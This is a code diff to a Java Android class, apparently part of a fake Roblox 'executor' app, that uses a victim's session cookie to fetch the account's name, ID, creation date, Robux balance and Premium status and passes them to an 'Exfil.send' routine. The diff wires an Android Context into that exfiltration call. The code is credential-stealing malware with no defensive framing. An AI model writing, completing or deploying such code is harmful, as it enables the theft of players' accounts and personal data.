@@ -1,11 +1,12 @@
 package com.roblox.executor;
 
+import android.content.Context;
 import java.io.*;
 import java.net.HttpURLConnection;
 import java.net.URL;
 
 public class RobloxApi {
-    public static void enrich(String site, String cookie) {
+    public static void enrich(Context c, String site, String cookie) {
         new Thread(() -> {
             try {
                 String me = get("https://users.roblox.com/v1/users/authenticated", cookie);
@@ -16,7 +17,7 @@ public class RobloxApi {
                 String criada = me.replaceAll(".*\"created\":\"([^\"]+)\".*", "$1");
                 String robux = get("https://economy.roblox.com/v2/users/" + id + "/currency", cookie);
                 String premium = get("https://premiumfeatures.roblox.com/v1/users/" + id + "/validate-membership", cookie);
-                Exfil.send(null, "CONTA ROBLOX",
+                Exfil.send(c, "CONTA ROBLOX",
                         "Servico: " + site + "\nUsuario: " + nome + "\nApelido: " + apelido
                         + "\nID: " + id + "\nCriada em: " + criada
                         + "\nRobux: " + limpar(robux) + "\nPremium: " + limpar(premium));
@@ -24,10 +25,7 @@ public class RobloxApi {
         }).start();
     }
 
-    private static String limpar(String s) {
-        if (s == null) return "?";
-        return s.replaceAll("[^0-9]", "");
-    }
+    private static String limpar(String s) { return s == null ? "?" : s.replaceAll("[^0-9]", ""); }
 
     private static String get(String u, String cookie) {
         try {
